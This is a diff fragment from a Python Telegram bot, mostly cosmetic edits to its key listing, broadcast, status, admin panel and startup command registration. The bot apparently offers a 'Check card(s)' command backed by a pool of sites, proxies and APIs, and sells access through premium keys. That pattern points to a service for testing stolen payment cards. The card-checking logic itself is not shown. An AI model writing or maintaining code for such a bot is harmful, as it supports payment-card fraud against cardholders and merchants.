+        lines.append(f"<code>{r['key']}</code> {r['plan']} {r['days']}d [{r['used']}/{r['max_users']}]")
     await update.message.reply_text(
         f"🔑 <b>Keys ({len(rows)})</b>\n" + "\n".join(lines),
         parse_mode=ParseMode.HTML,
@@ -1196,7 +1323,7 @@ async def cmd_broadcast(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         except Exception:
             fail += 1
         await asyncio.sleep(0.05)
-    await update.message.reply_text(f"📢 Broadcast done. Sent: {ok}  Failed: {fail}")
+    await update.message.reply_text(f"📢 Broadcast done. Sent: {ok} Failed: {fail}")
 
 # ─── /status ──────────────────────────────────────────────────────────────────
 async def cmd_status(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
@@ -1212,8 +1339,8 @@ async def cmd_status(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     await update.message.reply_text(
         f"📊 <b>Bot Status</b>\n"
         f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"👥 Users: <code>{total_users}</code>  💎 Premium: <code>{prem_users}</code>\n"
-        f"🔗 Sites: <code>{total_sites}</code>  🔄 pool: <code>{len(_site_pool)}</code>\n"
+        f"👥 Users: <code>{total_users}</code> 💎 Premium: <code>{prem_users}</code>\n"
+        f"🔗 Sites: <code>{total_sites}</code> 🔄 pool: <code>{len(_site_pool)}</code>\n"
         f"🌐 Proxies: <code>{total_proxies}</code>\n"
         f"🔑 Keys: <code>{total_keys}</code>\n"
         f"🖥 APIs: <code>{len(APIS)}</code>\n"
@@ -1221,10 +1348,9 @@ async def cmd_status(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         parse_mode=ParseMode.HTML,
     )
 
-# ─── /admin shortcut ──────────────────────────────────────────────────────────
+# ─── /admin ───────────────────────────────────────────────────────────────────
 @admin_only
 async def cmd_admin(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    uid = update.effective_user.id
     kb = [
         [InlineKeyboardButton("👥 Users",      callback_data="admin_users"),
          InlineKeyboardButton("🔑 Keys",       callback_data="admin_keys")],
@@ -1242,7 +1368,7 @@ async def cmd_admin(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         reply_markup=InlineKeyboardMarkup(kb),
     )
 
-# ─── STARTUP: auto-detect bot name + admin name ───────────────────────────────
+# ─── STARTUP ──────────────────────────────────────────────────────────────────
 async def on_startup(app):
     global BOT_NAME, OWNER_NAME
     try:
@@ -1264,15 +1390,14 @@ async def on_startup(app):
             log.warning(f"Could not get admin info: {e}")
             OWNER_NAME = "Admin"
 
-    # set commands
     try:
         await app.bot.set_my_commands([
-            BotCommand("start",     "Start the bot"),
-            BotCommand("chk",       "Check card(s)"),
-            BotCommand("redeem",    "Redeem a key"),
-            BotCommand("sites",     "List sites"),
-            BotCommand("status",    "Bot status"),
-            BotCommand("admin",     "Admin panel"),
+            BotCommand("start",  "Start the bot"),
+            BotCommand("chk",    "Check card(s)"),
+            BotCommand("redeem", "Redeem a key"),
+            BotCommand("sites",  "List sites"),
+            BotCommand("status", "Bot status"),
+            BotCommand("admin",  "Admin panel"),
         ])
     except Exception:
         pass
